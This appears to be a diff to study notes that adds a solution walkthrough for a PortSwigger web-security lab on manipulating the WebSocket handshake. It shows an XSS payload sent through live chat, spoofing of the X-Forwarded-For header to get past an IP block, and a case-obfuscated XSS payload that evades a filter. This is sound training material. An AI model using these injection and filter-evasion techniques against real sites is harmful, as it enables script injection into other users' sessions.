@@ -23,14 +23,27 @@ To solve the lab, use a WebSocket message to trigger an `alert()` popup in the s
 <details>
 <summary>
 
-### Practitioner [lab]():<br>
+### Practitioner [lab](https://portswigger.net/web-security/websockets/lab-manipulating-handshake-to-exploit-vulnerabilities):<br>Manipulating the WebSocket handshake to exploit vulnerabilities
 
 </summary>
 
 - Solution
     
     1. `: set modify_headers /X-Forwarded-For/1.1.1.1`
-    ```
-    ```
+        ```
+        ```
+
+    1. Go to live chat and try an XSS payload:
+        ```
+        <img src=1 onerror='alert(1);'>
+        ```
+    2. System will detect attack. Trying `X-Forwarded-For: 234` works.
+    3. Set X-Forwarded-For header for everything request.
+        ```
+        : set modify_headers /X-Forwarded-For/1234
+        ```
+    4. Trying out obfuscated XSS:
+        ```
+        <img src=1 oNeRrOr=alert`1`;>
 
 </details>
